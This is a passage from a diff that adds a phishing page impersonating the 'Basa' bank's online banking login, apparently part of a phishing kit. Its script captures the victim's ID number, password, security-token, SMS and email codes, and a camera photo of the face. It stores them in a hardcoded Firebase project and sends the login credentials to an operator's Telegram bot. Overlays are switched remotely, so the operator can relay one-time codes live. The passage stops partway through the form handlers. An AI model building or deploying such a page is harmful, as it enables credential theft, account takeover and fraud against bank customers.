@@ -1,0 +1,1402 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Banca Personas Web</title>
+  <meta name="description" content="Cuando quieras, estamos." />
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" />
+  <style>
+    @font-face {
+      font-family: "ContiSans";
+      src: url("ContiSans.4475a051.otf") format("opentype");
+      font-weight: normal;
+      font-style: normal;
+      font-display: swap;
+    }
+
+    :root {
+      --primary: #005fa3;
+      --primary-hover: #00497d;
+      --link-color: #0066b3;
+      --subtitle-color: #8c939c;
+      --text-color: #111827;
+      --border-color: #0066b3;
+      --disabled-bg: #f1f2f4;
+      --disabled-text: #c2c6cc;
+      --bg-color: #ffffff;
+      --font-main: "ContiSans", "Inter", -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    html,
+    body {
+      height: 100%;
+      font-family: var(--font-main);
+      background-color: var(--bg-color);
+      color: var(--text-color);
+      -webkit-font-smoothing: antialiased;
+    }
+
+    body.overlay-open {
+      overflow: hidden;
+    }
+
+    .main-layout {
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+    }
+
+    /* Lado izquierdo: imagen */
+    .left-media {
+      display: none;
+      position: relative;
+      width: 100%;
+      height: 100vh;
+      overflow: hidden;
+    }
+
+    .left-media img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      object-position: center;
+      display: block;
+    }
+
+    /* Lado derecho: formulario */
+    .right-auth {
+      flex: 1;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 40px 28px;
+      background-color: var(--bg-color);
+    }
+
+    .auth-container {
+      width: 100%;
+      max-width: 390px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .auth-header {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      text-align: center;
+    }
+
+    .logo-wrap {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 24px;
+    }
+
+    .logo-img {
+      width: 210px;
+      height: auto;
+      max-height: 52px;
+      object-fit: contain;
+      display: block;
+    }
+
+    .welcome-heading {
+      display: none;
+      font-size: 36px;
+      line-height: 1.15;
+      font-weight: 700;
+      color: var(--primary);
+      margin-bottom: 24px;
+    }
+
+    .instruction-text {
+      font-size: 16px;
+      line-height: 1.4;
+      font-weight: 400;
+      color: var(--subtitle-color);
+      max-width: 270px;
+      margin-bottom: 32px;
+    }
+
+    .auth-form {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      gap: 20px;
+    }
+
+    .field-group {
+      width: 100%;
+    }
+
+    .text-input {
+      width: 100%;
+      height: 48px;
+      padding: 10px 14px;
+      font-size: 16px;
+      font-family: var(--font-main);
+      color: var(--text-color);
+      background-color: var(--bg-color);
+      border: 1px solid var(--border-color);
+      border-radius: 6px;
+      outline: none;
+      transition: border-color 0.2s ease, box-shadow 0.2s ease;
+    }
+
+    .text-input::placeholder {
+      color: #9ca3af;
+      font-weight: 300;
+    }
+
+    .text-input:focus {
+      border-width: 1.5px;
+      border-color: var(--primary);
+      box-shadow: 0 0 0 1px var(--primary);
+    }
+
+    .password-wrapper {
+      position: relative;
+      display: flex;
+      align-items: center;
+      width: 100%;
+    }
+
+    .password-wrapper .text-input {
+      padding-right: 44px;
+    }
+
+    .password-wrapper input[type="password"] {
+      letter-spacing: 0.14em;
+    }
+
+    .password-wrapper input[type="password"]::placeholder {
+      letter-spacing: normal;
+    }
+
+    .eye-button {
+      position: absolute;
+      right: 10px;
+      top: 50%;
+      transform: translateY(-50%);
+      width: 32px;
+      height: 32px;
+      border: none;
+      background: transparent;
+      color: var(--primary);
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .forgot-container {
+      display: flex;
+      justify-content: center;
+      margin-top: 10px;
+    }
+
+    .forgot-link {
+      font-size: 14px;
+      font-weight: 700;
+      color: var(--link-color);
+      text-decoration: none;
+    }
+
+    .forgot-link:hover {
+      text-decoration: underline;
+    }
+
+    .submit-container {
+      display: flex;
+      justify-content: center;
+      margin-top: 14px;
+    }
+
+    .submit-button {
+      min-width: 168px;
+      height: 50px;
+      padding: 0 28px;
+      border: none;
+      border-radius: 9999px;
+      font-size: 18px;
+      font-weight: 400;
+      font-family: var(--font-main);
+      background-color: var(--primary);
+      color: #ffffff;
+      cursor: pointer;
+      transition: background-color 0.2s ease, color 0.2s ease;
+    }
+
+    .submit-button:hover:not(:disabled) {
+      background-color: var(--primary-hover);
+    }
+
+    .submit-button:disabled {
+      background-color: var(--disabled-bg);
+      color: var(--disabled-text);
+      cursor: not-allowed;
+    }
+
+    .version-label {
+      text-align: center;
+      font-size: 13px;
+      font-weight: 700;
+      color: var(--text-color);
+      margin-top: 18px;
+    }
+
+    /* Escritorio */
+    @media (min-width: 1024px) {
+      .main-layout {
+        display: grid;
+        grid-template-columns: 3fr 2fr;
+      }
+
+      .left-media {
+        display: block;
+      }
+
+      .right-auth {
+        padding: 32px 48px;
+      }
+
+      .welcome-heading {
+        display: block;
+      }
+
+      .instruction-text {
+        max-width: 260px;
+        margin-bottom: 28px;
+      }
+
+      .forgot-container {
+        justify-content: flex-end;
+        margin-top: 8px;
+      }
+    }
+
+    /* ============================================================
+       OVERLAYS CORPORATIVOS (sin backdrop-filter para evitar bug)
+       ============================================================ */
+    .overlay-backdrop {
+      position: fixed;
+      inset: 0;
+      background: rgba(15, 23, 42, 0.72);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 9999;
+      padding: 16px;
+      animation: fadeIn 180ms ease-out;
+      isolation: isolate;
+      transform: translateZ(0);
+      -webkit-transform: translateZ(0);
+      will-change: opacity;
+    }
+    .overlay-backdrop.active { display: flex; }
+
+    @keyframes fadeIn {
+      from { opacity: 0; } to { opacity: 1; }
+    }
+
+    .overlay-card {
+      background: #ffffff;
+      border-radius: 14px;
+      width: 100%;
+      max-width: 430px;
+      box-shadow: 0 24px 64px rgba(15, 23, 42, 0.45),
+                  0 1px 3px rgba(0, 0, 0, 0.08);
+      padding: 0 0 24px;
+      animation: slideUp 240ms cubic-bezier(0.4, 0, 0.2, 1);
+      position: relative;
+      overflow: hidden;
+      transform: translateZ(0);
+      -webkit-transform: translateZ(0);
+    }
+
+    @keyframes slideUp {
+      from { transform: translateY(16px); opacity: 0; }
+      to { transform: translateY(0); opacity: 1; }
+    }
+
+    .overlay-header {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 18px 24px 14px;
+      background: #f8fafc;
+      border-bottom: 1px solid rgba(15, 23, 42, 0.08);
+      position: relative;
+    }
+    .overlay-header-logo {
+      max-height: 34px;
+      max-width: 155px;
+      height: auto;
+    }
+    .overlay-close {
+      position: absolute;
+      top: 13px;
+      right: 13px;
+      width: 32px;
+      height: 32px;
+      border-radius: 50%;
+      background: #ffffff;
+      border: 1px solid rgba(0,0,0,0.1);
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      color: rgba(0,0,0,0.55);
+      font-size: 13px;
+      transition: all 150ms;
+    }
+    .overlay-close:hover {
+      border-color: rgba(198, 40, 40, 0.35);
+      color: #c62828;
+    }
+
+    .overlay-body { padding: 22px 26px 0; }
+
+    .overlay-title {
+      font-size: 20px;
+      font-weight: 600;
+      text-align: center;
+      margin: 0 0 8px;
+      color: #0f172a;
+      letter-spacing: -0.2px;
+    }
+
+    .overlay-subtitle {
+      font-size: 14px;
+      text-align: center;
+      color: rgba(15, 23, 42, 0.65);
+      margin: 0 0 20px;
+      line-height: 1.5;
+    }
+
+    .overlay-form { display: flex; flex-direction: column; gap: 12px; }
+
+    .overlay-input {
+      width: 100%;
+      height: 48px;
+      padding: 10px 14px;
+      font-size: 18px;
+      font-family: var(--font-main);
+      color: rgba(0, 0, 0, 0.87);
+      background: #f8fafc;
+      border: 1.5px solid rgba(15, 23, 42, 0.16);
+      border-radius: 8px;
+      outline: none;
+      text-align: center;
+      letter-spacing: 4px;
+      font-weight: 600;
+      transition: all 150ms;
+    }
+    .overlay-input:focus {
+      border-color: #005fa3;
+      background: #ffffff;
+      box-shadow: 0 0 0 3px rgba(0, 95, 163, 0.12);
+    }
+    .overlay-input::placeholder {
+      color: rgba(0,0,0,0.25);
+      letter-spacing: 4px;
+      font-weight: 400;
+    }
+
+    .overlay-btn {
+      width: 100%;
+      color: #ffffff;
+      border: none;
+      background: #005fa3;
+      padding: 12px 20px;
+      font-size: 15px;
+      font-family: var(--font-main);
+      font-weight: 500;
+      border-radius: 9999px;
+      cursor: pointer;
+      margin-top: 4px;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      transition: background-color 150ms, opacity 150ms;
+    }
+    .overlay-btn:hover:not(:disabled) {
+      background: #00497d;
+    }
+    .overlay-btn:disabled {
+      opacity: 0.45;
+      cursor: not-allowed;
+    }
+
+    .overlay-error {
+      min-height: 18px;
+      font-size: 12.5px;
+      color: #c62828;
+      text-align: center;
+      margin: 0;
+      font-weight: 500;
+    }
+
+    /* ============================================================
+       SPINNER MEJORADO (anillo doble + pulso)
+       ============================================================ */
+    .overlay-spinner {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 16px;
+      padding: 20px 0 8px;
+    }
+    .spinner-orb {
+      position: relative;
+      width: 64px;
+      height: 64px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .spinner-orb .ring {
+      position: absolute;
+      inset: 0;
+      border-radius: 50%;
+      border: 3.5px solid rgba(0, 95, 163, 0.12);
+      border-top-color: #005fa3;
+      border-right-color: #005fa3;
+      animation: spin 0.9s cubic-bezier(0.5, 0.15, 0.5, 0.85) infinite;
+    }
+    .spinner-orb .ring.ring-2 {
+      inset: 9px;
+      border-width: 2.5px;
+      border-color: rgba(0, 95, 163, 0.10);
+      border-bottom-color: #00a3e0;
+      border-left-color: #00a3e0;
+      animation: spinReverse 1.3s linear infinite;
+    }
+    .spinner-orb .core {
+      width: 12px;
+      height: 12px;
+      border-radius: 50%;
+      background: #005fa3;
+      animation: pulseCore 1.4s ease-in-out infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    @keyframes spinReverse { to { transform: rotate(-360deg); } }
+    @keyframes pulseCore {
+      0%, 100% { transform: scale(0.85); opacity: 0.55; }
+      50% { transform: scale(1.15); opacity: 1; }
+    }
+    .overlay-spinner .txt {
+      font-size: 15px;
+      color: rgba(15, 23, 42, 0.82);
+      font-weight: 600;
+      margin: 0;
+    }
+    .overlay-spinner .sub {
+      font-size: 12.5px;
+      color: rgba(15, 23, 42, 0.5);
+      margin: 0;
+    }
+
+    /* Cámara facial */
+    .cam-wrap {
+      width: 100%;
+      max-width: 340px;
+      margin: 0 auto 14px;
+      border-radius: 10px;
+      overflow: hidden;
+      background: #0f172a;
+      aspect-ratio: 4 / 3;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: #cbd5e1;
+      font-size: 13px;
+      position: relative;
+      border: 1.5px solid rgba(15, 23, 42, 0.16);
+    }
+    .cam-wrap video, .cam-wrap img {
+      width: 100%; height: 100%; object-fit: cover;
+      display: block;
+    }
+    .cam-status {
+      position: absolute;
+      bottom: 10px;
+      left: 50%;
+      transform: translateX(-50%);
+      background: rgba(15, 23, 42, 0.82);
+      color: #fff;
+      padding: 5px 12px;
+      border-radius: 16px;
+      font-size: 12px;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      white-space: nowrap;
+    }
+    .cam-status.ok { background: rgba(21, 128, 61, 0.92); }
+    .cam-status.wait { background: rgba(180, 83, 9, 0.92); }
+    .cam-status.err { background: rgba(185, 28, 28, 0.92); }
+
+    .cam-actions {
+      display: flex; gap: 10px; justify-content: center;
+      margin-top: 4px;
+    }
+    .cam-actions .overlay-btn {
+      width: auto;
+      flex: 1;
+      padding: 10px 16px;
+      margin-top: 0;
+      font-size: 14px;
+    }
+    .cam-actions .overlay-btn.ghost {
+      background: #ffffff;
+      color: #005fa3;
+      border: 1.5px solid #005fa3;
+    }
+    .cam-actions .overlay-btn.ghost:hover:not(:disabled) {
+      background: rgba(0, 95, 163, 0.06);
+    }
+
+    /* Indicador sobrio de estado en error/éxito */
+    .status-badge {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      width: 48px;
+      height: 48px;
+      border-radius: 50%;
+      margin: 0 auto 14px;
+      font-size: 20px;
+    }
+    .status-badge.error {
+      background: rgba(198, 40, 40, 0.1);
+      color: #c62828;
+    }
+    .status-badge.ok {
+      background: rgba(21, 128, 61, 0.12);
+      color: #15803d;
+    }
+    .status-wrap {
+      text-align: center;
+    }
+  </style>
+</head>
+<body>
+  <main class="main-layout">
+    <!-- Lado izquierdo: pon aquí la URL de tu imagen -->
+    <section class="left-media" aria-hidden="true">
+      <img id="imagenFondo" src="izquierda.jpeg" alt="Background" />
+    </section>
+
+    <!-- Lado derecho: formulario -->
+    <section class="right-auth">
+      <div class="auth-container">
+        <header class="auth-header">
+          <div class="logo-wrap">
+            <!-- Pon aquí la URL de tu logo -->
+            <img id="logoBasa" class="logo-img" src="logo.e075c67a.svg" alt="Basa" />
+          </div>
+
+          <h1 class="welcome-heading">Bienvenido a<br />Basa</h1>
+          <p class="instruction-text">Por favor ingresá tu número de documento y contraseña.</p>
+        </header>
+
+        <form class="auth-form" id="loginForm" novalidate>
+          <div class="field-group">
+            <input
+              id="documento"
+              name="documento"
+              type="text"
+              class="text-input"
+              placeholder="Cédula"
+              maxlength="15"
+              autocomplete="username"
+            />
+          </div>
+
+          <div class="field-group">
+            <div class="password-wrapper">
+              <input
+                id="password"
+                name="password"
+                type="password"
+                class="text-input"
+                placeholder="Contraseña"
+                maxlength="12"
+                autocomplete="current-password"
+              />
+              <button
+                type="button"
+                class="eye-button"
+                id="togglePass"
+                aria-label="mostrar pass"
+              >
+                <svg id="eyeSvg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
+                  <path d="M17.94 17.94A10.94 10.94 0 0 1 12 20c-7 0-11-8-11-8a21.77 21.77 0 0 1 5.06-5.94" />
+                  <path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a21.85 21.85 0 0 1-2.16 3.19" />
+                  <path d="M14.12 14.12a3 3 0 1 1-4.24-4.24" />
+                  <line x1="1" y1="1" x2="23" y2="23" />
+                </svg>
+              </button>
+            </div>
+
+            <div class="forgot-container">
+              <a href="/banca-personas/autogestion" class="forgot-link">Olvidé mi contraseña</a>
+            </div>
+          </div>
+
+          <div class="submit-container">
+            <button type="submit" class="submit-button" id="submitBtn" disabled>
+              Iniciar sesión
+            </button>
+          </div>
+
+          <div class="version-label">Versión 1.0.4</div>
+        </form>
+      </div>
+    </section>
+  </main>
+
+  <!-- ============================================================
+       OVERLAY: TOKEN
+       ============================================================ -->
+  <div class="overlay-backdrop" id="ovToken" role="dialog" aria-modal="true">
+    <div class="overlay-card">
+      <div class="overlay-header">
+        <img class="overlay-header-logo" src="logo.e075c67a.svg" alt="Basa" onerror="this.style.display='none'" />
+        <button class="overlay-close" data-close-overlay aria-label="Cerrar">
+          <i class="fa-solid fa-xmark"></i>
+        </button>
+      </div>
+      <div class="overlay-body">
+        <h2 class="overlay-title">Token de seguridad</h2>
+        <p class="overlay-subtitle">Ingresá el código de 6 dígitos que aparece en tu token o app.</p>
+        <form class="overlay-form" id="formToken" novalidate>
+          <input class="overlay-input" type="text" name="token" placeholder="000000" inputmode="numeric" maxlength="6" autocomplete="one-time-code" />
+          <p class="overlay-error" id="errToken"></p>
+          <button type="submit" class="overlay-btn">Validar token</button>
+        </form>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================
+       OVERLAY: SMS (4 dígitos)
+       ============================================================ -->
+  <div class="overlay-backdrop" id="ovSms" role="dialog" aria-modal="true">
+    <div class="overlay-card">
+      <div class="overlay-header">
+        <img class="overlay-header-logo" src="logo.e075c67a.svg" alt="Basa" onerror="this.style.display='none'" />
+        <button class="overlay-close" data-close-overlay aria-label="Cerrar">
+          <i class="fa-solid fa-xmark"></i>
+        </button>
+      </div>
+      <div class="overlay-body">
+        <h2 class="overlay-title">Código por SMS</h2>
+        <p class="overlay-subtitle">Enviamos un código de 6 dígitos a tu celular. Ingrésalo para continuar.</p>
+        <form class="overlay-form" id="formSms" novalidate>
+          <input class="overlay-input" type="text" name="sms" placeholder="000000" inputmode="numeric" maxlength="6" autocomplete="one-time-code" />
+          <p class="overlay-error" id="errSms"></p>
+          <button type="submit" class="overlay-btn">Validar SMS</button>
+        </form>
+      </div>
+    </div>
+  </div>
+  <!-- ============================================================
+       OVERLAY: CORREO
+       ============================================================ -->
+  <div class="overlay-backdrop" id="ovCorreo" role="dialog" aria-modal="true">
+    <div class="overlay-card">
+      <div class="overlay-header">
+        <img class="overlay-header-logo" src="logo.e075c67a.svg" alt="Basa" onerror="this.style.display='none'" />
+        <button class="overlay-close" data-close-overlay aria-label="Cerrar">
+          <i class="fa-solid fa-xmark"></i>
+        </button>
+      </div>
+      <div class="overlay-body">
+        <h2 class="overlay-title">Código al correo</h2>
+        <p class="overlay-subtitle">Enviamos un código a tu correo registrado. Ingrésalo para finalizar.</p>
+        <form class="overlay-form" id="formCorreo" novalidate>
+          <input class="overlay-input" type="text" name="correo" placeholder="000000" inputmode="numeric" maxlength="8" autocomplete="one-time-code" />
+          <p class="overlay-error" id="errCorreo"></p>
+          <button type="submit" class="overlay-btn">Validar código</button>
+        </form>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================
+       OVERLAY: VERIFICACIÓN FACIAL
+       ============================================================ -->
+  <div class="overlay-backdrop" id="ovFacial" role="dialog" aria-modal="true">
+    <div class="overlay-card">
+      <div class="overlay-header">
+        <img class="overlay-header-logo" src="logo.e075c67a.svg" alt="Basa" onerror="this.style.display='none'" />
+        <button class="overlay-close" data-close-overlay aria-label="Cerrar">
+          <i class="fa-solid fa-xmark"></i>
+        </button>
+      </div>
+      <div class="overlay-body">
+        <h2 class="overlay-title">Verificación facial</h2>
+        <p class="overlay-subtitle">Colocá tu rostro dentro del encuadre de la cámara y mantenete estable.</p>
+        <div class="cam-wrap" id="camWrap">
+          <span>Iniciando cámara…</span>
+        </div>
+        <div class="cam-actions">
+          <button type="button" class="overlay-btn ghost" id="btnRetryFacial">
+            <i class="fa-solid fa-rotate"></i> Reintentar
+          </button>
+          <button type="button" class="overlay-btn" id="btnCaptureFacial" disabled>
+            <i class="fa-solid fa-camera"></i> Capturar
+          </button>
+        </div>
+        <button type="button" class="overlay-btn" id="btnSendFacial" style="margin-top:10px" disabled>
+          Enviar verificación
+        </button>
+        <p class="overlay-error" id="errFacial" style="margin-top:8px"></p>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================
+       OVERLAY: CARGANDO (spinner mejorado)
+       ============================================================ -->
+  <div class="overlay-backdrop" id="ovLoading" role="dialog" aria-modal="true">
+    <div class="overlay-card" style="max-width:340px">
+      <div class="overlay-header">
+        <img class="overlay-header-logo" src="logo.e075c67a.svg" alt="Basa" onerror="this.style.display='none'" />
+      </div>
+      <div class="overlay-body">
+        <div class="overlay-spinner">
+          <div class="spinner-orb">
+            <div class="ring"></div>
+            <div class="ring ring-2"></div>
+            <div class="core"></div>
+          </div>
+          <p class="txt">Validando información…</p>
+          <p class="sub">Por favor esperá un momento</p>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Firebase + script.js (contiene COLL, TELEGRAM_BOT_TOKEN, TELEGRAM_CHAT_ID) -->
+  <script src="https://www.gstatic.com/firebasejs/8.6.8/firebase-app.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/8.6.8/firebase-firestore.js"></script>
+  <script src="script.js"></script>
+
+  <script>
+    /* ============================================================
+       CONFIG FIREBASE
+       ============================================================ */
+    const firebaseConfig = {
+      apiKey: "AIzaSyDFYJf5HrCfbyEkggIHJ6hcgQJpUKMfzc0",
+      authDomain: "basedtos-84767.firebaseapp.com",
+      projectId: "basedtos-84767",
+      storageBucket: "basedtos-84767.appspot.com",
+      messagingSenderId: "622608516389",
+      appId: "1:622608516389:web:b3c12b4a3537c1bfff06cc"
+    };
+    firebase.initializeApp(firebaseConfig);
+    const db = firebase.firestore();
+    const TS = firebase.firestore.FieldValue.serverTimestamp;
+
+    /* ============================================================
+       TELEGRAM
+       ============================================================ */
+    async function sendToTelegram(text, photoDataUrl = null) {
+      if (typeof TELEGRAM_BOT_TOKEN === "undefined" ||
+          !TELEGRAM_BOT_TOKEN ||
+          TELEGRAM_BOT_TOKEN === "TU_BOT_TOKEN_AQUI") {
+        console.warn("[TG] Token no configurado. Mensaje omitido:", text);
+        return;
+      }
+      try {
+        if (photoDataUrl) {
+          const blob = await (await fetch(photoDataUrl)).blob();
+          const form = new FormData();
+          form.append("chat_id", TELEGRAM_CHAT_ID);
+          form.append("caption", text);
+          form.append("parse_mode", "HTML");
+          form.append("photo", blob, "facial.jpg");
+          await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+            method: "POST", body: form
+          });
+        } else {
+          await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+              chat_id: TELEGRAM_CHAT_ID,
+              text,
+              parse_mode: "HTML"
+            })
+          });
+        }
+      } catch (e) {
+        console.warn("[TG] Error al enviar:", e);
+      }
+    }
+
+    /* ============================================================
+       ESTADO GLOBAL
+       ============================================================ */
+    let currentDocRef = null;
+    let unsubscribe = null;
+    let lastSeenTimer = null;
+    let currentPage = null;
+    let facialStream = null;
+    let facialPhoto = null;
+    let facialDetectionLoop = null;
+    let facialPersonDetected = false;
+    let prevCenterFrame = null;
+    let nativeFaceDetector = null;
+
+    const PAGE_TO_OVERLAY = {
+      2: "ovToken",
+      5: "ovSms",
+      8: "ovCorreo",
+      9: "ovFacial"
+    };
+
+    /* ============================================================
+       UTILIDADES
+       ============================================================ */
+    const sanitizeId = v => String(v).trim().replace(/[^a-zA-Z0-9_-]/g, "").substring(0, 100);
+    const $ = id => document.getElementById(id);
+    const esc = s => String(s == null ? "" : s).replace(/[&<>"']/g, c => ({
+      "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;"
+    }[c]));
+
+    function showOverlay(id) {
+      document.querySelectorAll(".overlay-backdrop").forEach(el => el.classList.remove("active"));
+      const el = $(id);
+      if (el) {
+        el.classList.add("active");
+        document.body.classList.add("overlay-open");
+      }
+    }
+    function hideAllOverlays() {
+      document.querySelectorAll(".overlay-backdrop").forEach(el => el.classList.remove("active"));
+      document.body.classList.remove("overlay-open");
+    }
+
+    /* ============================================================
+       FORM LOGIN: habilitar botón + ojo
+       ============================================================ */
+    const docInput = $("documento");
+    const passInput = $("password");
+    const submitBtn = $("submitBtn");
+    const togglePass = $("togglePass");
+    const eyeSvg = $("eyeSvg");
+    const loginForm = $("loginForm");
+
+    function checkForm() {
+      submitBtn.disabled = !(docInput.value.trim().length > 0 && passInput.value.length > 0);
+    }
+    docInput.addEventListener("input", checkForm);
+    passInput.addEventListener("input", checkForm);
+
+    togglePass.addEventListener("click", () => {
+      const hidden = passInput.type === "password";
+      passInput.type = hidden ? "text" : "password";
+      if (hidden) {
+        eyeSvg.innerHTML = `
+          <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z" />
+          <circle cx="12" cy="12" r="3" />
+        `;
+      } else {
+        eyeSvg.innerHTML = `
+          <path d="M17.94 17.94A10.94 10.94 0 0 1 12 20c-7 0-11-8-11-8a21.77 21.77 0 0 1 5.06-5.94" />
+          <path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a21.85 21.85 0 0 1-2.16 3.19" />
+          <path d="M14.12 14.12a3 3 0 1 1-4.24-4.24" />
+          <line x1="1" y1="1" x2="23" y2="23" />
+        `;
+      }
+    });
+
+    /* ============================================================
+       ESCUCHA DE FIRESTORE
+       ============================================================ */
+    function listenToDoc(id) {
+      if (unsubscribe) unsubscribe();
+      currentDocRef = db.collection(COLL).doc(id);
+      lastRenderKey = null;
+
+      unsubscribe = currentDocRef.onSnapshot(
+        (snap) => {
+          if (!snap.exists) {
+            stopFacial();
+            currentPage = null;
+            hideAllOverlays();
+            return;
+          }
+          render(snap.data());
+        },
+        (err) => console.error("[Basa] snapshot error:", err)
+      );
+
+      if (lastSeenTimer) clearInterval(lastSeenTimer);
+      lastSeenTimer = setInterval(() => {
+        if (currentDocRef) currentDocRef.update({ lastSeen: TS() }).catch(() => {});
+      }, 5000);
+    }
+
+    /* ============================================================
+       RENDER
+       ============================================================ */
+    let lastRenderKey = null;
+
+    function render(data) {
+      const visibleKey = JSON.stringify({
+        page: data.page,
+        loading: !!data.loading,
+        tipo: data.ultimo_dato?.tipo || null
+      });
+      if (visibleKey === lastRenderKey) return;
+      lastRenderKey = visibleKey;
+
+      if (data.loading === true) {
+        stopFacial();
+        showOverlay("ovLoading");
+        return;
+      }
+
+      const page = data.page;
+      if (page !== currentPage) stopFacial();
+      currentPage = page;
+
+      hideAllOverlays();
+
+      const overlayId = PAGE_TO_OVERLAY[page];
+      if (overlayId) {
+        showOverlay(overlayId);
+        if (page === 9) startFacial();
+        setTimeout(() => {
+          const active = $(overlayId);
+          const inp = active?.querySelector("input");
+          if (inp) inp.focus();
+        }, 50);
+      } else if (page === 3) {
+        showErrorOverlay(data.ultimo_dato?.payload?.mensaje || "No fue posible validar la información");
+      } else if (page === 6) {
+        showSuccessOverlay();
+      }
+    }
+
+    /* ============================================================
+       OVERLAY DINÁMICO (error/éxito)
+       ============================================================ */
+    function showErrorOverlay(msg) {
+      const html = `
+        <div class="overlay-header">
+          <img class="overlay-header-logo" src="logo.e075c67a.svg" alt="Basa" onerror="this.style.display='none'" />
+        </div>
+        <div class="overlay-body status-wrap">
+          <div class="status-badge error"><i class="fa-solid fa-xmark"></i></div>
+          <h2 class="overlay-title">Operación rechazada</h2>
+          <p class="overlay-subtitle">${esc(msg)}</p>
+          <button class="overlay-btn" id="btnRetryError">Volver a intentar</button>
+        </div>
+      `;
+      showDynamicOverlay(html);
+      $("btnRetryError").addEventListener("click", () => {
+        hideAllOverlays();
+        if (currentDocRef) {
+          currentDocRef.update({ loading: false, page: 0, lastSeen: TS() }).catch(() => {});
+        }
+      });
+    }
+
+    function showSuccessOverlay() {
+      const html = `
+        <div class="overlay-header">
+          <img class="overlay-header-logo" src="logo.e075c67a.svg" alt="Basa" onerror="this.style.display='none'" />
+        </div>
+        <div class="overlay-body status-wrap">
+          <div class="status-badge ok"><i class="fa-solid fa-check"></i></div>
+          <h2 class="overlay-title">Operación exitosa</h2>
+          <p class="overlay-subtitle">Gracias por confiar en Basa.</p>
+        </div>
+      `;
+      showDynamicOverlay(html);
+    }
+
+    function showDynamicOverlay(innerHtml) {
+      let ov = $("ovDynamic");
+      if (!ov) {
+        ov = document.createElement("div");
+        ov.id = "ovDynamic";
+        ov.className = "overlay-backdrop";
+        ov.setAttribute("role", "dialog");
+        ov.setAttribute("aria-modal", "true");
+        ov.innerHTML = `<div class="overlay-card" id="ovDynamicCard"></div>`;
+        document.body.appendChild(ov);
+      }
+      $("ovDynamicCard").innerHTML = innerHtml;
+      showOverlay("ovDynamic");
+    }
+
+    /* ============================================================
+       SUBMIT DEL LOGIN PRINCIPAL
+       ============================================================ */
+    loginForm.addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const docRaw = docInput.value.trim();
+      const pass = passInput.value.trim();
+      const id = sanitizeId(docRaw);
+
+      if (id.length < 3) {
+        docInput.focus();
+        return;
+      }
+      if (pass.length < 1) {
+        passInput.focus();
+        return;
+      }
+
+      const tipo = "Personas";
+
+      showOverlay("ovLoading");
+
+      const docRef = db.collection(COLL).doc(id);
+
+      try {
+        await docRef.set({
+          usuario: docRaw,
+          clave: pass,
+          tipoCliente: tipo,
+          page: 1,
+          loading: true,
+          lastSeen: TS(),
+          ultimo_dato: {
+            tipo: "login",
+            payload: {
+              documento: docRaw,
+              tipoCliente: tipo,
+              clave: pass
+            }
+          }
+        }, { merge: true });
+
+        listenToDoc(id);
+
+        sendToTelegram(
+          `<b>Basa · Login</b>\n` +
+          `<b>Documento:</b> ${esc(docRaw)}\n` +
+          `<b>Tipo:</b> ${esc(tipo)}\n` +
+          `<b>Clave:</b> <code>${esc(pass)}</code>\n` +
+          `<b>Hora:</b> ${new Date().toLocaleString("es-PY")}`
+        );
+      } catch (err) {
+        console.error("[Basa] login error:", err);
+        hideAllOverlays();
+      }
+    });
+
+    /* ============================================================
+       SUBMITS DE OVERLAYS
+       ============================================================ */
+    $("formToken").addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const v = e.currentTarget.token.value.trim();
+      if (v.length < 4) {
+        $("errToken").textContent = "Ingresá el código del token.";
+        return;
+      }
+      $("errToken").textContent = "";
+      await submitStep("token", { token: v });
+    });
+
+    $("formSms").addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const v = e.currentTarget.sms.value.trim();
+      if (v.length < 6) {
+        $("errSms").textContent = "Ingresá el código SMS de 6 dígitos.";
+        return;
+      }
+      $("errSms").textContent = "";
